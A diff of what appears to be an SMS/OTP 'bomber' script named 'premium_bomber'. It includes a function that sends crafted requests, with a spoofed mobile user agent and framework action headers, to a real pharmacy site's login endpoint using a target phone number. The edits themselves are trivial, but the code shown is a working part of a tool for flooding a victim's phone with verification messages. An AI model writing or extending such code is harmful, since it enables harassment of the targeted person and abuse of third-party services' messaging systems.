@@ -44,7 +44,7 @@ logger = logging.getLogger("premium_bomber")
 user_sessions: dict = {}
 _http_session: Optional[aiohttp.ClientSession] = None
 _curl_sem: Optional[asyncio.Semaphore] = None
-_running_tasks: set = set()   # track all bombing tasks for cleanup
+_running_tasks: set = set()
 
 
 def is_valid_target(num: str) -> bool:
@@ -97,7 +97,7 @@ def hit_davaindia(phone):
     try:
         url = "https://www.davaindia.com/login"
         headers = {
-            "User-Agent": "Mozilla/5.0 (Linux; Android 15;)",
+            "User-Agent": "Mozilla/5.0 (Linux; Android 15;)", 
             "Accept": "text/x-component",
             "next-action": "7f33025487127b4bbf3f7340bda4060f91de1931ea",
             "next-router-state-tree": "%5B%22%22%2C%7B%22children%22%3A%5B%22(screens)%22%2C%7B%22children%22%3A%5B%22(auth)%22%2C%7B%22children%22%3A%5B%22login%22%2C%7B%22children%22%3A%5B%22PAGE%22%2C%7B%7D%2Cnull%2Cnull%5D%7D%2Cnull%2Cnull%5D%7D%2Cnull%2Cnull%5D%7D%2Cnull%2Cnull%5D%7D%2Cnull%2Cnull%2Ctrue%5D",
